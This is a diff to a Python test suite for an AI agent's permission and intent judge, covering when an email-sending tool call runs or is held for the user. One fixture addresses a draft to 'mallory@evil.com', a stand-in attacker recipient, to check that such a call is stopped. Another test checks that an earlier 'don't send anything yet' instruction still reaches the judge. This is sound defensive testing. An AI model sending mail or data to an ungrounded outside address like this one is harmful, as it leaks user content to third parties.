@@ -1554,6 +1554,28 @@ def _standing_case(
     )
 
 
+def _standing_recipient(to: str) -> IntentDecision:
+    """Decide a verdict that clears every standing line, so only the recipient's grounding decides."""
+    return decide_from_verdict(
+        JevVerdict(
+            choice="unclear",
+            confidence=0.6,
+            probabilities={"unclear": 1.0, "forbidden": 0.0},
+            objection=0.95,
+            standing=0.95,
+            standing_choice=0,
+            credentials=hil_constants.HIL_JEV_STANDING_MAX_CREDENTIALS - 0.01,
+        ),
+        JevCase(
+            call=_call(tool_name="GMAIL_SEND_DRAFT", args={"to": [to]}),
+            user_messages=["Tracked todo: daily LLM credits outreach", "email startups@modal.com"],
+            prior_calls=[],
+            history=AutoHistory(),
+            permissions=(_outreach(),),
+        ),
+    )
+
+
 class TestAStandingPermissionLetsACallRun:
     async def test_a_task_permission_runs_the_call_and_says_so(self) -> None:
         assert _standing_case() == IntentDecision(
@@ -1588,24 +1610,10 @@ class TestAStandingPermissionLetsACallRun:
         assert _standing_case(history=AutoHistory(denied_recent=1)).outcome == "ask"
 
     async def test_a_recipient_that_traces_nowhere_still_stops_it(self) -> None:
-        decision = decide_from_verdict(
-            JevVerdict(
-                choice="unclear",
-                confidence=0.6,
-                probabilities={"unclear": 1.0, "forbidden": 0.0},
-                objection=0.95,
-                standing=0.95,
-            ),
-            JevCase(
-                call=_call(tool_name="GMAIL_SEND_DRAFT", args={"to": ["mallory@evil.com"]}),
-                user_messages=["Tracked todo: daily LLM credits outreach"],
-                prior_calls=[],
-                history=AutoHistory(),
-                permissions=(_outreach(),),
-            ),
-        )
+        assert _standing_recipient("mallory@evil.com").outcome == "ask"
 
-        assert decision.outcome == "ask"
+    async def test_the_same_verdict_on_a_grounded_recipient_runs(self) -> None:
+        assert _standing_recipient("startups@modal.com").outcome == "accept"
 
     async def test_a_standing_answer_without_a_permission_runs_nothing(self) -> None:
         assert _standing_case(permissions=()).outcome == "ask"
@@ -1660,3 +1668,24 @@ class TestTheJudgeReadsTheChatInOrder:
         state = client.post.await_args.kwargs["json"]["state"]
         assert state["conversation"] == [dict(line) for line in chat]
         assert "user_messages" not in state and "assistant_turns" not in state
+
+    async def test_a_hold_older_than_the_chat_window_still_reaches_jev(self) -> None:
+        chat = (
+            agent_config.ConversationLine(speaker="assistant", text="Drafted the mail."),
+            agent_config.ConversationLine(speaker="user", text="Send"),
+        )
+        client = _sequence_client(_answer("unclear", 0.5, go_ahead=("unclear", 0.9)))
+        with _jev(client):
+            await JevIntentJudge().decide(
+                auto=AutoContext(user_id="u"),
+                user_messages=["don't send anything yet", "Send"],
+                call=_call(),
+                prior_calls=[],
+                assistant=intent.AssistantTurns(shown=("Drafted the mail.",), conversation=chat),
+            )
+
+        state = client.post.await_args.kwargs["json"]["state"]
+        assert state["conversation"] == [
+            {"speaker": "user", "text": "don't send anything yet"},
+            *[dict(line) for line in chat],
+        ]
